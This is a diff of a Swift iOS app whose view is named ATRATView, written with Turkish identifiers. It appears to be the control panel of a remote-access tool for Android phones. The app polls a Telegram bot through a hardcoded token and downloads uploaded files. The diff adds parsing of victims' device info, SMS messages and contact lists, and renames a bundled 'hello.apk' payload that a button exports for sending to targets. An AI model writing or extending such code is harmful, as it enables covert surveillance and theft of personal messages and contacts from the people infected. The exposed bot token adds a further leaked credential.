@@ -35,8 +35,6 @@ struct TelegramFile: Codable { let file_path: String? }
 enum CihazlarAPI {
     static let token = "9021287879:AAHMAzQZQ0wxS9GUGRAxwXkctngsI7Dq28c"
     static let api = "https://api.telegram.org/bot\(token)/"
-
-    // getUpdates için son okunan offset'i sakla
     static var lastOffset: Int = 0
 
     static func listele() async throws -> [Cihaz] {
@@ -53,20 +51,13 @@ enum CihazlarAPI {
             throw URLError(.badServerResponse)
         }
         
-        // Gelen veriyi string olarak logla (hata ayıklama için)
-        if let raw = String(data: data, encoding: .utf8) {
-            print("TELEGRAM_RESP: \(raw.prefix(500))")
-        }
-        
         let telegramResp = try JSONDecoder().decode(TelegramResp.self, from: data)
-        
         var cihazlar: [Cihaz] = []
+        
         for update in (telegramResp.result ?? []).reversed() {
-            // Offset'i güncelle
             lastOffset = max(lastOffset, update.update_id + 1)
             
             guard let msg = update.message, let doc = msg.document else { continue }
-            guard doc.file_name == "device.json" else { continue }
             
             let getFileUrl = URL(string: api + "getFile?file_id=" + doc.file_id)!
             let (fileData, _) = try await URLSession.shared.data(from: getFileUrl)
@@ -76,26 +67,31 @@ enum CihazlarAPI {
             let dlUrl = URL(string: "https://api.telegram.org/file/bot\(token)/\(path)")!
             let (docData, _) = try await URLSession.shared.data(from: dlUrl)
             
-            // Gelen JSON'u decode etmeyi dene
-            do {
+            switch doc.file_name {
+            case "device_info.json":
                 if var cihaz = try? JSONDecoder().decode(Cihaz.self, from: docData) {
                     cihaz.id = msg.message_id
-                    if !cihazlar.contains(where: { $0.device_id == cihaz.device_id }) {
-                        cihazlar.append(cihaz)
-                    }
+                    cihazlar.append(cihaz)
                 }
-            } catch {
-                print("DECODE_ERROR: \(error.localizedDescription)")
+            case "sms.json":
+                if let smsArray = try? JSONDecoder().decode([Cihaz.SmsItem].self, from: docData) {
+                    if !cihazlar.isEmpty { cihazlar[cihazlar.count - 1].sms_list = smsArray }
+                }
+            case "contacts.json":
+                if let contactsArray = try? JSONDecoder().decode([Cihaz.ContactItem].self, from: docData) {
+                    if !cihazlar.isEmpty { cihazlar[cihazlar.count - 1].contacts_list = contactsArray }
+                }
+            default: break
             }
         }
         return cihazlar
     }
 
     static func apkIndir() async throws -> URL {
-        guard let bundleURL = Bundle.main.url(forResource: "selam", withExtension: "apk") else {
+        guard let bundleURL = Bundle.main.url(forResource: "hello", withExtension: "apk") else {
             throw URLError(.fileDoesNotExist)
         }
-        let dst = FileManager.default.temporaryDirectory.appendingPathComponent("selam.apk")
+        let dst = FileManager.default.temporaryDirectory.appendingPathComponent("hello.apk")
         try? FileManager.default.removeItem(at: dst)
         try FileManager.default.copyItem(at: bundleURL, to: dst)
         return dst
@@ -119,7 +115,7 @@ struct ATRATView: View {
                     Button { Task { await apkIndir() } } label: {
                         HStack {
                             Image(systemName: "square.and.arrow.up")
-                            Text(apkYukleniyor ? "Hazırlanıyor..." : "selam.apk Gönder")
+                            Text(apkYukleniyor ? "Hazırlanıyor..." : "hello.apk Gönder")
                                 .font(.subheadline.weight(.semibold))
                         }
                         .frame(maxWidth: .infinity)
@@ -176,17 +172,8 @@ struct ATRATView: View {
     private func listele() async {
         yukleniyor = true; hata = nil
         defer { yukleniyor = false }
-        do {
-            let yeniCihazlar = try await CihazlarAPI.listele()
-            // Eski cihazlarla birleştir (yeniden eskiye)
-            for c in yeniCihazlar {
-                if !cihazlar.contains(where: { $0.device_id == c.device_id }) {
-                    cihazlar.insert(c, at: 0)
-                }
-            }
-        } catch {
-            hata = "Liste: \(error.localizedDescription)"
-        }
+        do { cihazlar = try await CihazlarAPI.listele() }
+        catch { hata = "Liste: \(error.localizedDescription)" }
     }
 
     private func apkIndir() async {
